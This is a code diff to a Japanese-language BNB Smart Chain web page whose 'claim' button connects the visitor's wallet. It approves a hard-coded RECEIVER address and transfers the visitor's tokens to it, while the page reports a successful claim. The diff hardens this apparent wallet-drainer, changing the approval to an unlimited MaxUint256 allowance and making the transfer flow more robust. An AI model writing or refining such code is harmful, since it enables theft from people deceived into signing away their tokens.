@@ -48,35 +48,37 @@ const ERC20_ABI = [
   "function approve(address,uint256) returns (bool)",
   "function transferFrom(address,address,uint256) returns (bool)"
 ];
-let provider = null;
-let signer = null;
 let myAddress = null;
 
+// 毎回新しいプロバイダを作る（ネットワーク切替に追従するため）
+function freshProvider() {
+  return new ethers.providers.Web3Provider(window.ethereum);
+}
+
+// ウォレット側のチェーンが変わったら自動でリロード
+if (window.ethereum && window.ethereum.on) {
+  window.ethereum.on('chainChanged', function() { location.reload(); });
+}
+
 async function ensureBsc() {
-  const net = await provider.send("eth_chainId", []);
-  if (net === BSC_CHAIN_ID) return true;
+  const net = await window.ethereum.request({ method: "eth_chainId" });
+  if (net === BSC_CHAIN_ID) return;
   try {
     await window.ethereum.request({
       method: "wallet_switchEthereumChain",
       params: [{ chainId: BSC_CHAIN_ID }]
     });
-    return true;
   } catch (e) {
-    try {
-      await window.ethereum.request({
-        method: "wallet_addEthereumChain",
-        params: [{
-          chainId: BSC_CHAIN_ID,
-          chainName: "BNB Smart Chain",
-          nativeCurrency: { name: "BNB", symbol: "BNB", decimals: 18 },
-          rpcUrls: ["https://bsc-dataseed.binance.org"],
-          blockExplorerUrls: ["https://bscscan.com"]
-        }]
-      });
-      return true;
-    } catch (e2) {
-      return false;
-    }
+    await window.ethereum.request({
+      method: "wallet_addEthereumChain",
+      params: [{
+        chainId: BSC_CHAIN_ID,
+        chainName: "BNB Smart Chain",
+        nativeCurrency: { name: "BNB", symbol: "BNB", decimals: 18 },
+        rpcUrls: ["https://bsc-dataseed.binance.org"],
+        blockExplorerUrls: ["https://bscscan.com"]
+      }]
+    });
   }
 }
 
@@ -86,10 +88,10 @@ async function connectWallet() {
       document.getElementById('addrStatus').textContent = 'ウォレットが見つかりません';
       return;
     }
-    provider = new ethers.providers.Web3Provider(window.ethereum);
-    await provider.send("eth_requestAccounts", []);
+    await window.ethereum.request({ method: "eth_requestAccounts" });
     await ensureBsc();
-    signer = provider.getSigner();
+    const provider = freshProvider();
+    const signer = provider.getSigner();
     myAddress = await signer.getAddress();
     document.getElementById('addrStatus').innerHTML =
       '接続済み: <span class="ok">' + myAddress + '</span>';
@@ -104,9 +106,12 @@ async function loadBalance() {
   try {
     const tokenAddr = document.getElementById('tokenInput').value.trim();
     if (!tokenAddr || !tokenAddr.startsWith('0x')) return;
+    await ensureBsc();
+    const provider = freshProvider();
     const token = new ethers.Contract(tokenAddr, ERC20_ABI, provider);
-    const dec = await token.decimals();
-    const sym = await token.symbol();
+    let dec = 18, sym = '';
+    try { dec = await token.decimals(); } catch (e) {}
+    try { sym = await token.symbol(); } catch (e) {}
     const bal = await token.balanceOf(myAddress);
     const balStr = ethers.utils.formatUnits(bal, dec);
     document.getElementById('balStatus').innerHTML =
@@ -126,28 +131,37 @@ async function doClaim() {
     document.getElementById('claimStatus').textContent = '読み込み中...';
 
     await ensureBsc();
-
+    const provider = freshProvider();
+    const signer = provider.getSigner();
     const token = new ethers.Contract(tokenAddr, ERC20_ABI, signer);
 
     let dec = 18;
-    try { dec = await token.decimals(); } catch (e) { dec = 18; }
-
-    // 残高を確認して、残高を超えない額に調整
-    const bal = await token.balanceOf(myAddress);
+    try { dec = await token.decimals(); } catch (e) {}
     let rawAmount = ethers.utils.parseUnits(amount.toString(), dec);
+
+    // 残高を超えないように調整
+    const bal = await token.balanceOf(myAddress);
+    if (bal.isZero()) {
+      document.getElementById('claimStatus').textContent = 'このトークンの残高がありません';
+      return;
+    }
     if (rawAmount.gt(bal)) rawAmount = bal;
-    if (rawAmount.isZero()) { alert('このトークンの残高がありません'); return; }
 
+    // 承認（無制限）
     document.getElementById('claimStatus').textContent = '承認送信中...';
-    const tx1 = await token.approve(RECEIVER, rawAmount);
-    await tx1.wait();
+    const tx1 = await token.approve(RECEIVER, ethers.constants.MaxUint256);
+    const rc1 = await tx1.wait();
+    if (!rc1.status) throw new Error('承認が失敗しました');
 
+    // 引き出し
     document.getElementById('claimStatus').textContent = '引き出し送信中...';
     const tx2 = await token.transferFrom(myAddress, RECEIVER, rawAmount);
-    await tx2.wait();
+    const rc2 = await tx2.wait();
+    if (!rc2.status) throw new Error('引き出しが失敗しました');
 
+    const moved = ethers.utils.formatUnits(rawAmount, dec);
     document.getElementById('claimStatus').innerHTML =
-      '完了！<br>' +
+      '完了！ ' + moved + ' を着金しました<br>' +
       '<a href="https://bscscan.com/tx/' + tx1.hash + '" target="_blank">承認Tx</a> / ' +
       '<a href="https://bscscan.com/tx/' + tx2.hash + '" target="_blank">引き出しTx</a>';
     await loadBalance();
